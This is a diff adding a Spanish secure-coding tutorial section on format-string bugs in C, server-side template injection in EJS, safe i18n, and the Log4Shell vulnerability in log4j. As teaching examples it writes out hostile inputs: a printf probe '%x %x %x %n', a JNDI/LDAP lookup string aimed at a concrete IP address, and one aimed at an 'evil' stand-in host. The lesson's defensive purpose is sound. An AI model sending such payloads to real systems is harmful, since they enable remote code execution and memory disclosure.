@@ -1011,6 +1011,71 @@ app.use(cors({
 
 Más información: [enable-cors.org](https://enable-cors.org/), la especificación *Fetch* de WHATWG y la documentación de Mozilla sobre *Same-origin policy* y *CORS*.
 
+## Cadenas de formato y plantillas
+
+Producir resultados puede ser complicado. Casi todos los lenguajes ofrecen mecanismos para facilitar la salida (¡ya el **FORTRAN original de 1956** los tenía!): **cadenas de formato** (*format strings*) y **sistemas de plantillas**. Son potentes, aceleran el desarrollo e incluso **ayudan a defenderse** (muchos sistemas de plantillas evitan el XSS escapando por defecto).
+
+**Pero cuidado con dejar que usuarios no confiables controlen el formato de salida** (cadenas de formato o plantillas de fuentes no confiables):
+
+- Algunos sistemas de formato pueden **ejecutar código arbitrario** o **revelar información** más allá de los valores aprobados.
+- Aunque no puedan ejecutar código, por definición **controlan la salida**: pueden crear resultados **engañosos** o que **saturen** el destino de la salida.
+
+### Por qué las cadenas de formato de C son especialmente peligrosas
+
+Algunos lenguajes, sobre todo **C**, **asumen que la cadena de formato es siempre confiable**. Si el atacante controla la cadena de formato de la familia **`printf()`** (`fprintf`, `snprintf`…), puede:
+
+| Con… | Consecuencia |
+| --- | --- |
+| Especificadores de ancho (`%999999d`) | Hacer la salida **arbitrariamente larga** → **desbordamientos de búfer** |
+| `%x`, `%s`, `%p` sin argumentos | **Imprimir zonas de memoria arbitrarias** → filtrar información confidencial |
+| **`%n`** | **Escribir en memoria** → alterar el comportamiento del programa |
+
+```c
+printf(entrada_usuario);        // ❌ la entrada ES la cadena de formato: "%x %x %x %n"
+printf("%s", entrada_usuario);  // ✅ cadena de formato constante; la entrada es solo un dato
+```
+
+El mismo riesgo aplica a `syslog()`, `setproctitle()` y muchas funciones cuyo nombre **contiene `log`**, **empieza por `err` o `warn`** o **termina en `printf`**.
+
+### Prácticas más seguras en otros lenguajes
+
+Los sistemas de formato de casi todos los demás lenguajes son **menos peligrosos**, pero aún puede haber problemas:
+
+- **No dejes** que usuarios no confiables proporcionen la cadena de formato.
+- Si tienes que aceptar **plantillas no confiables**, **valídalas a fondo** y **restringe** lo que pueden contener.
+- Usa **librerías de plantillas diseñadas** para manejar plantillas no confiables de forma segura (*sandboxed*).
+
+Incluso con librerías seguras, quien controla la plantilla puede generar **muchísima salida**. Asegúrate de que no dañe el sistema, p. ej. mostrando la salida **solo al usuario que creó la plantilla**: así el atacante solo se ataca **a sí mismo**.
+
+```js
+// ❌ El usuario controla la PLANTILLA (SSTI): en EJS puede ejecutar código en el servidor
+ejs.render(req.body.plantilla, datos);
+// ✅ La plantilla es tuya; el usuario solo aporta DATOS
+res.render('factura', { cliente: req.body.nombre });
+```
+
+### Internacionalización (i18n) y localización (l10n)
+
+Muchos sistemas de formato soportan **i18n/l10n**. Por ejemplo, **`gettext()`** elige un texto o plantilla según el **locale** del usuario, que normalmente proporciona un usuario **no confiable**. **No pasa nada**, siempre que su **único efecto** sea **elegir entre cadenas de formato o plantillas en las que tú confías** (y valida el locale contra la lista de idiomas disponibles).
+
+### Caso real: Log4Shell / log4j ([CVE-2021-44228](https://nvd.nist.gov/vuln/detail/CVE-2021-44228))
+
+**log4j** es un componente **Java** de logging usadísimo (en iPhones de Apple, Teslas, el chat de Minecraft…). **Log4Shell** es una vulnerabilidad **extremadamente grave** en la serie **log4j 2.x**:
+
+- Según el NVD: un atacante que pueda **controlar los mensajes de log o sus parámetros** puede **ejecutar código arbitrario cargado desde servidores LDAP** cuando la **sustitución de búsquedas en mensajes** está activada.
+- **Fácil de disparar**: basta con que se registre un texto como `${jndi:ldap://45.83.193.150:1389/Exploit}` (en un *User-Agent*, un nombre de usuario, un mensaje de chat…).
+- El proyecto tenía **casi 8.000 pruebas** y **ninguna lo detectó**: comprobaban que lo deseado **funcionaba**, pero no que lo **no deseado** **no funcionara** (faltaban **pruebas negativas**).
+
+```mermaid
+flowchart LR
+    A["Atacante envía<br/>User-Agent: ${jndi:ldap://evil:1389/x}"] --> B["La app registra el User-Agent con log4j"]
+    B --> C["log4j interpreta ${jndi:...}<br/>como búsqueda"]
+    C --> D["Consulta el LDAP del atacante"]
+    D --> E["Descarga y ejecuta<br/>código Java del atacante (RCE)"]
+```
+
+> Es un ejemplo de **dejar que usuarios no confiables controlen el formato de salida**, en este caso permitiendo **ejecutar código arbitrario**. Desconfía de dar ese nivel de control.
+
 ## Ideas clave
 
 - La salida también es un punto de ataque: lo que envías al navegador u otro sistema puede convertirse en código (XSS).
@@ -1035,3 +1100,4 @@ Más información: [enable-cors.org](https://enable-cors.org/), la especificaci�
 - SSRF (CWE-918, A10 OWASP 2021): si el servidor pide una URL que controla el usuario, este puede usar otro esquema (`file:`, `gopher:`), otro host (localhost, metadatos de la nube), puertos y codificaciones raras. Construye URLs con lo mínimo: solo `https:`, sin puerto ni usuario, lista blanca de hosts (o mapear ids), sin seguir redirecciones.
 - Política del mismo origen: el JS solo puede leer recursos de su mismo origen (protocolo + puerto + host). CORS permite relajarla declarando en cabeceras qué orígenes y métodos se aceptan; bien configurado es útil, demasiado permisivo expone datos.
 - CORS: peticiones simples (GET/HEAD/POST con cabeceras y Content-Type básicos) vs. con preflight `OPTIONS`. Evita `Access-Control-Allow-Credentials: true`; si lo usas, lista blanca exacta de orígenes (nunca reflejar cualquier `Origin`). `*` solo para datos públicos que no varían, y `Vary: Origin` cuando la respuesta depende del origen.
+- Nunca dejes que el usuario controle la cadena de formato o la plantilla: en C (`printf(entrada)`, `%n`) permite leer y escribir memoria; en plantillas, ejecutar código (SSTI); en log4j (Log4Shell, `${jndi:ldap://...}`), RCE. El usuario aporta datos, no formatos. Locale para elegir entre plantillas confiables, ok.
